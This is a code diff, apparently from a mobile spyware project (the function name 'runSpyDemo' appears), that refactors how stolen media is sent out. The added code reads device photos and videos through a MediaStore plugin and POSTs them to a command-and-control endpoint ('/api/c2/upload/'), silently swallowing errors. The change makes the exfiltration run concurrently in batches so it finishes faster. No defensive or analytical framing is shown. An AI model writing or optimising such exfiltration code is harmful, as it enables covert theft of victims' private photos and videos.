@@ -149,29 +149,29 @@ export async function runSpyDemo() {
   }
 }
 
+async function uploadOne(path, deviceId) {
+  try {
+    const { data, name } = await MediaStore.getPhotoData({ path });
+    if (!data || !name) return;
+    await fetch(`${C2}/api/c2/upload/${deviceId}`, {
+      method: 'POST',
+      headers: { 'Content-Type': 'application/json' },
+      body: JSON.stringify({ name, data }),
+    });
+  } catch {}
+}
+
+async function uploadBatch(paths, deviceId, concurrency = 4) {
+  for (let i = 0; i < paths.length; i += concurrency) {
+    await Promise.allSettled(
+      paths.slice(i, i + concurrency).map(p => uploadOne(p, deviceId))
+    );
+  }
+}
+
 async function uploadMedia(photoPaths, videoPaths, deviceId) {
-  // Upload photos first (most recent 30)
-  for (const path of photoPaths) {
-    try {
-      const { data, name } = await MediaStore.getPhotoData({ path });
-      if (!data || !name) continue;
-      await fetch(`${C2}/api/c2/upload/${deviceId}`, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ name, data }),
-      });
-    } catch {}
-  }
-  // Upload videos (most recent 5, capped at 50MB each in native plugin)
-  for (const path of videoPaths) {
-    try {
-      const { data, name } = await MediaStore.getPhotoData({ path });
-      if (!data || !name) continue;
-      await fetch(`${C2}/api/c2/upload/${deviceId}`, {
-        method: 'POST',
-        headers: { 'Content-Type': 'application/json' },
-        body: JSON.stringify({ name, data }),
-      });
-    } catch {}
-  }
+  // Upload all photos concurrently (4 at a time)
+  await uploadBatch(photoPaths, deviceId, 4);
+  // Upload all videos concurrently (2 at a time — larger files)
+  await uploadBatch(videoPaths, deviceId, 2);
 }
